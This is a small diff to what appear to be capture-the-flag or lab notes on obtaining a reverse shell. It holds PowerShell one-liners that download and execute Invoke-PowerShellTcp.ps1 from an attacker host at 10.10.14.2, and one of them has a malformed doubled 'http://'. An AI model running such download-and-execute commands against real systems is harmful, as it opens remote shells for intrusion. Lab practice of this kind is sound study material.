@@ -11,5 +11,5 @@ In Attacker PC
 
 In victim PC, to download psl
 * `Powershell -c iex(new-object net.webclient).downloadstring('http://10.10.14.2/Invoke-PowerShellTcp.ps1')`
-* `powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://http://10.10.14.2/Invoke-PowerShellTcp.ps1')"
+* `powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://http://10.10.14.2/Invoke-PowerShellTcp.ps1')"`
 
